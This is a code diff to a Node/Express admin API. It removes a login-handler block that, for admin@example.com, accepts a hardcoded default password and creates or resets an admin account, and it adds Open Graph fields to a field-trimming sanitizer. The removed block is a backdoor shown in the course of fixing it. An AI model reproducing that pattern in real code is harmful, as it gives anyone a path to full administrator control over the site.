@@ -46,30 +46,7 @@ const loginLimiter = rateLimit({
 export const auth = Router();
 auth.post('/login', loginLimiter, validate(loginSchema), wrap(async (req, res) => {
   const reqEmail = req.body.email.toLowerCase().trim();
-  let user = await User.findOne({ email: reqEmail });
-
-  // Self-healing default admin user creation or password synchronization
-  if (reqEmail === 'admin@example.com') {
-    const defaultPass = process.env.SEED_ADMIN_PASSWORD || 'ChangeMe!12345';
-    const isMaster = req.body.password === 'ChangeMe!12345' || req.body.password === defaultPass;
-    if (isMaster) {
-      if (!user) {
-        user = await User.create({
-          email: 'admin@example.com',
-          name: 'Admin',
-          role: 'admin',
-          passwordHash: await bcrypt.hash(req.body.password, 12),
-        });
-      } else {
-        const isMatch = await bcrypt.compare(req.body.password, user.passwordHash);
-        if (!isMatch) {
-          user.passwordHash = await bcrypt.hash(req.body.password, 12);
-          await user.save();
-        }
-      }
-    }
-  }
-
+  const user = await User.findOne({ email: reqEmail });
   const ok = user && (await bcrypt.compare(req.body.password, user.passwordHash));
   if (!ok) return res.status(401).json({ error: 'Invalid credentials' });
   res.json({ token: signToken(user), user: { email: user.email, name: user.name, role: user.role } });
@@ -100,7 +77,7 @@ const resources = {
 function sanitize(key, body, isCreate) {
   const b = { ...body };
   delete b._id; delete b.createdAt; delete b.updatedAt; delete b.__v;
-  for (const field of ['name', 'title', 'summary', 'excerpt', 'priceNote', 'heroImage', 'heroImageAlt', 'image', 'alt', 'caption']) {
+  for (const field of ['name', 'title', 'summary', 'excerpt', 'priceNote', 'heroImage', 'heroImageAlt', 'image', 'alt', 'caption', 'ogTitle', 'ogDescription', 'ogImage']) {
     if (typeof b[field] === 'string') b[field] = b[field].trim();
   }
   if (b.sortOrder !== undefined) b.sortOrder = Math.max(0, Number(b.sortOrder) || 0);
